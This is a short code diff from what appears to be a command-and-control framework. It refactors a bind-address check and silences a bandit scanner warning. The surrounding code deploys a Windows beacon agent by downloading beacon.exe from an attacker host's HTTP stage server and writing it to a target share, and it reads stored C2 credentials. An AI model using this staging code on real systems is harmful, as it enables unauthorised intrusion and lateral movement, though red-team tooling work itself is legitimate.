@@ -50,6 +50,7 @@ from pathlib import Path
 from typing import Any
 
 from core.hardening import sanitize_filename as _sanitize_filename
+from core.network import is_unspecified_bind
 from modules.c2_credentials import read_credentials
 from modules.outcome_bus import SESSIONS_DIR
 
@@ -1066,7 +1067,7 @@ def _stage_host(payload: dict, target: str) -> str:
         The stage host, or an empty string when none resolves.
     """
     bind = str(payload.get("c2_bind_address", "") or "").strip()
-    if bind not in ("", "0.0.0.0", "::", "*"):
+    if not is_unspecified_bind(bind):
         return bind
     route = _reachable_source_ip(target).strip()
     if route:
@@ -1886,7 +1887,7 @@ def _deploy_windows_beacon_agent(
     dest = share / f"{_sanitize_filename(expected)}.exe"
     url = f"http://{lhost}:{http_port}/s/beacon.exe"
     try:
-        with urllib.request.urlopen(url, timeout=20) as response:
+        with urllib.request.urlopen(url, timeout=20) as response:  # nosec B310 - local stage server URL
             data = response.read()
         dest.write_bytes(data)
     except Exception as exc:
